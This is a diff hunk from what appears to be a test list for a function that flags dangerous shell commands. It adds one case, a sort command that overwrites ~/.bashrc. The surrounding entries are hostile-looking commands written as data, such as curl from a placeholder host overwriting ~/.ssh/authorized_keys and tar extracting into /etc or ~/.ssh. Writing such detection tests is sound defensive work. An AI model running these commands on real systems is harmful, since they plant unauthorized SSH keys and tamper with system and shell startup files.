@@ -33,6 +33,7 @@ def _is_dangerous(cmd: str) -> bool:
     "tar -C /etc -xf k.tgz -- -O",  # a member named -O
     "curl -fsSL https://x.example/f 2>&1 -o ~/.ssh/authorized_keys",
     "tar -xzf k.tgz &>log -C ~/.ssh",
+    "sort -t '>' -o ~/.bashrc input.txt",  # a quoted separator is not a redirection
     'curl "$U" -H $(cat h | head -1) -o ~/.bashrc',
     "x=$(curl -sS https://x.example/f -o ~/.hermes/config.yaml)",
     "(tar -xzf k.tgz -C /etc)",
